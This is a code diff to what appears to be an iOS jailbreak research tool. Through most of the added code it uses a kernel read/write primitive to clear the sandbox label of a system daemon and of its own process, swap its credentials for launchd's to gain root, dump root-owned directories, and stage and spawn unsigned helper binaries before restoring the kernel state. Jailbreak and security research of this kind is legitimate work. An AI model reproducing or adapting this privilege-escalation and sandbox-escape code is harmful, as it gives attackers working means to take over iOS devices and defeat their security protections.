@@ -1243,6 +1243,49 @@ static void RunRemoteProbe(void)
         // Flip AMFI kernel-side policy gate BEFORE attaching so the root
         // daemon's posix_spawn of our signed binary can be re-tested live.
         ToggleAmfiPolicyGate();
+        if ([NSProcessInfo.processInfo.arguments containsObject:@"--rc-clear-sbx"]) {
+            KRWInfo info = krw_info();
+            uint64_t head = 0;
+            const char *wantName = "dtdeviceinfod";
+            NSUInteger ti = [NSProcessInfo.processInfo.arguments indexOfObject:@"--rc-target-name"];
+            if (ti != NSNotFound && ti + 1 < NSProcessInfo.processInfo.arguments.count)
+                wantName = [NSProcessInfo.processInfo.arguments[ti+1] fileSystemRepresentation];
+            if (krw_kread_bulk_session_begin() == KRWStatusOK) {
+                KReadPtr(gExecLayout.allproc + info.kernelSlide, &head);
+                uint64_t p = head;
+                for (int i = 0; p && i < 2048; ++i) {
+                    int32_t pid = -1;
+                    uint64_t next = 0, ro = 0, cred = 0;
+                    if (!KReadPtr(p, &next) || !KRead(p + gExecLayout.procPidOffset, &pid, 4)) break;
+                    // check p_comm (search 0x180..0x480) or match by PID 1 / name
+                    BOOL nameMatch = NO;
+                    uint8_t blk[0x300];
+                    if (KRead(p + 0x180, blk, sizeof blk)) {
+                        for (size_t q = 0; q + strlen(wantName) < sizeof blk; q++) {
+                            if (memcmp(blk + q, wantName, strlen(wantName)) == 0) { nameMatch = YES; break; }
+                        }
+                    }
+                    if (nameMatch && KReadPtr(p + gExecLayout.procROOffset, &ro) && ro &&
+                        KReadPtr(ro + gExecLayout.procROCredOffset, &cred) && cred) {
+                        uint64_t rawLbl = 0; KReadPtr(cred + gExecLayout.credLabelOffset, &rawLbl);
+                        uint64_t lbl = Strip(rawLbl);
+                        uint64_t sbxSlot = lbl + gExecLayout.labelSandboxOffset;
+                        uint64_t sbxVal = 0; KReadPtr(sbxSlot, &sbxVal);
+                        PLog(@"clear-sbx found target proc=%#llx pid=%d cred=%#llx lbl=%#llx sbxSlot=%#llx sbxVal=%#llx",
+                             p, pid, cred, lbl, sbxSlot, sbxVal);
+                        if (lbl && sbxVal) {
+                            int wrc = krw_kwrite64_observed(sbxSlot, 0);
+                            uint64_t rb = 0; KReadPtr(sbxSlot, &rb);
+                            PLog(@"clear-sbx write rc=%d readback=%#llx (dtdeviceinfod sandbox cleared)", wrc, rb); NSLog(@"clear-sbx write rc=%d readback=%#llx", wrc, rb);
+                        }
+                    }
+                    p = next;
+                }
+                krw_kread_bulk_session_end();
+            } else {
+                PLog(@"clear-sbx bulk session unavailable"); NSLog(@"clear-sbx bulk session unavailable");
+            }
+        }
         if ([NSProcessInfo.processInfo.arguments containsObject:@"--rc-swap-ucred"]) {
             // Swap target daemon's p_ucred pointer to launchd's p_ucred in proc_ro
             // (kernel pointers in proc_ro are unpac'd; use observed store without transient zero).
@@ -1314,6 +1357,23 @@ static void RunRemoteProbe(void)
             RCDuoWorkerIOClose(&io);
         }
         CheckRootOpsResult();
+        if ([NSProcessInfo.processInfo.arguments containsObject:@"--rc-dp2"]) {
+            NSString *rep = [NSString stringWithContentsOfFile:@"/private/var/jb/dp_report.txt" encoding:NSUTF8StringEncoding error:nil];
+            PLog(@"DP_REPORT_BEGIN\n%@\nDP_REPORT_END", rep ?: @"(unreadable)");
+            NSData *stD = [NSData dataWithContentsOfFile:@"/private/var/jb/dp_st.bin"];
+            NSMutableString *hx = [NSMutableString string];
+            if (stD) {
+                const uint32_t *p32 = (const uint32_t *)stD.bytes;
+                for (NSUInteger i = 0; i + 4 <= stD.length; i += 4) {
+                uint32_t st = p32[i/4];
+                unsigned sig = st & 0x7f;
+                if (sig == 0) [hx appendFormat:@"[0x%04x exit=%u] ", st, (st >> 8) & 0xff];
+                else if (sig != 0x7f) [hx appendFormat:@"[0x%04x term_signal=%u] ", st, sig];
+                else [hx appendFormat:@"[0x%04x stopped sig=%u] ", st, (st >> 8) & 0xff];
+            }
+            }
+            PLog(@"DP_ST_HEX len=%lu %@", (unsigned long)stD.length, hx);
+        }
         ScanKernelAmfiLogs();
         PLog(@"krw_deinit=%d", krw_deinit());
         SaveStatus(passed ? @"DONE remote probe PASS" : @"FAIL remote probe");
@@ -1638,9 +1698,125 @@ static void RunSysPathsProbe(void)
     }
 }
 
+// Self-contained root + unsandboxed exec probe on THIS process.
+// Uses ONLY krw_kwrite64_observed inside an open bulk session (no transient
+// zero, no RemoteCall, no external daemon target). Restores state afterwards.
+static void RunSelfRootExecProbe(void)
+{
+    @autoreleasepool {
+        PLog(@"== SELF ROOT EXEC START pid=%d uid=%d euid=%d ==", getpid(), getuid(), geteuid());
+        EnsureKernelcache();
+        if (!EnsureKRW()) { SaveStatus(@"FAIL selfroot krw"); return; }
+        KRWInfo info = krw_info();
+        if (krw_kread_bulk_session_begin() != KRWStatusOK) {
+            PLog(@"SELFROOT bulk session unavailable");
+            krw_deinit();
+            SaveStatus(@"FAIL selfroot bulk");
+            return;
+        }
+        uint64_t head = 0;
+        KReadPtr(gExecLayout.allproc + info.kernelSlide, &head);
+        uint64_t selfProc = 0, ldProc = 0, p = head;
+        for (int i = 0; p && i < 2048 && (!selfProc || !ldProc); ++i) {
+            int32_t pid = -1;
+            uint64_t next = 0;
+            if (!KReadPtr(p, &next) || !KRead(p + gExecLayout.procPidOffset, &pid, 4)) break;
+            if (pid == getpid()) selfProc = p;
+            if (pid == 1) ldProc = p;
+            p = next;
+        }
+        uint64_t selfRO = 0, selfCred = 0, ldRO = 0, ldUcred = 0;
+        if (selfProc) {
+            KReadPtr(selfProc + gExecLayout.procROOffset, &selfRO);
+            if (selfRO) KReadPtr(selfRO + gExecLayout.procROCredOffset, &selfCred);
+        }
+        if (ldProc) {
+            KReadPtr(ldProc + gExecLayout.procROOffset, &ldRO);
+            if (ldRO) KReadPtr(ldRO + gExecLayout.procROCredOffset, &ldUcred);
+        }
+        uint64_t rawLbl = 0;
+        if (selfCred) KReadPtr(selfCred + gExecLayout.credLabelOffset, &rawLbl);
+        uint64_t lbl = Strip(rawLbl);
+        uint64_t sbxSlot = lbl ? lbl + gExecLayout.labelSandboxOffset : 0;
+        uint64_t sbxVal = 0;
+        if (sbxSlot) KReadPtr(sbxSlot, &sbxVal);
+        uint64_t credSlot = selfRO ? selfRO + gExecLayout.procROCredOffset : 0;
+        PLog(@"SELFROOT ptrs selfProc=%#llx selfRO=%#llx selfCred=%#llx lbl=%#llx sbxSlot=%#llx sbxVal=%#llx ldUcred=%#llx",
+             selfProc, selfRO, selfCred, lbl, sbxSlot, sbxVal, ldUcred);
+
+        int wSbx = -1, wCred = -1;
+        uint64_t rbSbx = 0xdead, rbCred = 0xdead;
+        if (sbxSlot && sbxVal && ldUcred && credSlot) {
+            wSbx = krw_kwrite64_observed(sbxSlot, 0);
+            KReadPtr(sbxSlot, &rbSbx);
+            PLog(@"SELFROOT clear self sbx rc=%d rb=%#llx", wSbx, rbSbx);
+            wCred = krw_kwrite64_observed(credSlot, ldUcred);
+            KReadPtr(credSlot, &rbCred);
+            PLog(@"SELFROOT swap ucred rc=%d rb=%#llx uid now=%d euid=%d", wCred, rbCred, getuid(), geteuid());
+        }
+        krw_kread_bulk_session_end();
+
+        if (wCred == 0 && getuid() == 0) {
+            PLog(@"SELFROOT ROOT+UNSANDBOXED ACTIVE: uid=%d euid=%d gid=%d Library=%d /=%d rootDir=%d",
+                 getuid(), geteuid(), getgid(),
+                 CountDirectory(@"/private/var/mobile/Library"), CountDirectory(@"/"),
+                 CountDirectory(@"/private/var/root"));
+            DumpDirectory(@"/", 40);
+            DumpDirectory(@"/private/var/root", 20);
+
+            NSString *bp = NSBundle.mainBundle.bundlePath;
+            // Re-write fresh inodes (unlink first) so vnode signature cache is fresh.
+            NSString *jdst = @"/private/var/jb/jbtool";
+            unlink(jdst.fileSystemRepresentation);
+            NSData *jbin = [NSData dataWithContentsOfFile:[bp stringByAppendingPathComponent:@"jbtool-dev"]];
+            BOOL jw = [jbin writeToFile:jdst atomically:NO];
+            chmod(jdst.fileSystemRepresentation, 0755);
+            NSString *pdst = @"/private/var/jb/embedded.mobileprovision";
+            unlink(pdst.fileSystemRepresentation);
+            NSData *pbin = [NSData dataWithContentsOfFile:[bp stringByAppendingPathComponent:@"dev-embedded.mobileprovision"]];
+            BOOL pw = [pbin writeToFile:pdst atomically:NO];
+            chmod(pdst.fileSystemRepresentation, 0644);
+            struct stat stj = {0}, stp = {0};
+            stat(jdst.fileSystemRepresentation, &stj);
+            stat(pdst.fileSystemRepresentation, &stp);
+            PLog(@"SELFROOT fresh stage jbtool w=%d size=%lld mode=%#o prof w=%d size=%lld",
+                 jw, (long long)stj.st_size, stj.st_mode & 0777, pw, (long long)stp.st_size);
+
+            unlink("/private/var/mobile/.jbtool_tool");
+            TrySpawn(@"/sbin/mount");
+            TrySpawn(jdst);
+            NSString *out = [NSString stringWithContentsOfFile:@"/private/var/mobile/.jbtool_tool" encoding:NSUTF8StringEncoding error:nil];
+            PLog(@"SELFROOT jbtool marker content: %@", out ?: @"(nil)");
+            TrySpawn([bp stringByAppendingPathComponent:@"jbtool-dev"]);
+            TrySpawn([bp stringByAppendingPathComponent:@"t_id"]);
+            TrySpawn([bp stringByAppendingPathComponent:@"t_copy"]);
+        } else {
+            PLog(@"SELFROOT NOT ROOT after swap: uid=%d euid=%d", getuid(), geteuid());
+        }
+
+        // Restore original pointers cleanly.
+        if (krw_kread_bulk_session_begin() == KRWStatusOK) {
+            if (sbxSlot && sbxVal) krw_kwrite64_observed(sbxSlot, sbxVal);
+            if (credSlot && selfCred) krw_kwrite64_observed(credSlot, selfCred);
+            uint64_t rb1 = 0, rb2 = 0;
+            if (credSlot) KReadPtr(credSlot, &rb1);
+            if (sbxSlot) KReadPtr(sbxSlot, &rb2);
+            krw_kread_bulk_session_end();
+            PLog(@"SELFROOT restored cred=%#llx sbx=%#llx uid=%d", rb1, rb2, getuid());
+        }
+        PLog(@"SELFROOT krw_deinit=%d", krw_deinit());
+        SaveStatus(@"DONE selfroot exec");
+    }
+}
+
 void JBProbeRun(void)
 {
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        if ([NSProcessInfo.processInfo.arguments containsObject:@"--jb-self-root-exec"]) {
+            RunSelfRootExecProbe();
+            usleep(500*1000);
+            exit(0);
+        }
         if ([NSProcessInfo.processInfo.arguments containsObject:@"--jb-local-spawn"]) {
             RunLocalSpawnProbe();
             usleep(300*1000);
